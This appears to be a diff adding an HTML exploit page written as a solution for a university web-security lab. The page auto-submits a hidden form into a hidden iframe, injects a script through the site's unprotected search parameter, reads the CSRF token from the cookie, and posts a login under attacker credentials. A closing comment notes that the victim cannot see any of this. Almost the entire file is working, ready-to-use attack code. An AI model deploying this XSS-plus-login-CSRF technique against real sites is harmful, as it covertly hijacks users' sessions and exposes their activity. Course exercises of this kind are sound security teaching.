@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<body>
+
+<iframe name="frame" hidden> </iframe>
+<form action="https://project2.ecen4133.org/search?csrfdefense=1&xssdefense=0" id="form" method="GET" target="frame">
+  <input type="hidden" name="xssdefense" value="0" />
+  <input type="hidden" name="csrfdefense" value="1" />
+  
+  <input type="hidden" name="q" value="
+	<script>
+ 		$(window).on('load', function(){
+			let tok = document.cookie.split('=')[1];
+			$.post('https://project2.ecen4133.org/login?csrfdefense=1&xssdefense=0',
+				{username: 'attacker', password: 'l33th4x', csrf_token: tok});
+		});
+	</script>"
+  />
+</form>
+
+<script>
+  document.getElementById('form').submit();
+</script>
+
+</body>
+</html>
+
+<!-- Send a GET request to site with three parameters: xssdefense, csrfdefense, and the search parameter (q). No XSS protections allows us to embed JS into the site. In the JS, we grab the csrf_token and then make a post request with the attacker login information. This all takes place in a hidden iframe so the victim cannot see -->
